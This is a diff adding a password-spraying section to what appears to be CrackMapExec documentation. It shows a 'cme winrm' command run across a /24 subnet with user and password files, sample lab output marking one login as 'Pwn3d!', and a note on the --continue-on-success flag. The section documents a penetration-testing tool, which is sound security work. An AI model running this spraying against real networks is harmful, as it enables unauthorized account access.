@@ -28,6 +28,21 @@ WINRM       192.168.255.131 5985   192.168.255.131  [*] http://192.168.255.131:5
 WINRM       192.168.255.131 5985   192.168.255.131  [+] GOLD\user:password (Pwn3d!)
 ```
 
+## Password spraying (without bruteforce)
+
+```
+#~ cme winrm 192.168.1.0/24 -u userfile -p passwordfile
+```
+
+Expected Results:
+
+```
+WINRM       192.168.255.131 5985   ROGER            [*] http://192.168.255.131:5985/wsman
+WINRM       192.168.255.131 5985   ROGER            [-] GOLD\test1:pass1 "Failed to authenticate the user test1 with ntlm"
+WINRM       192.168.255.131 5985   ROGER            [+] GOLD\bonclay:Password@123 (Pwn3d!)
+```
+
+**Note**: By default CME will exit after a successful login is found. Using the `--continue-on-success` flag will continue spraying even after a valid password is found. Usefull for spraying a single password against a large user list.
 --------------------------------------------------------------------------------------------------------------------------------------------------------
 
 ## Execute Command
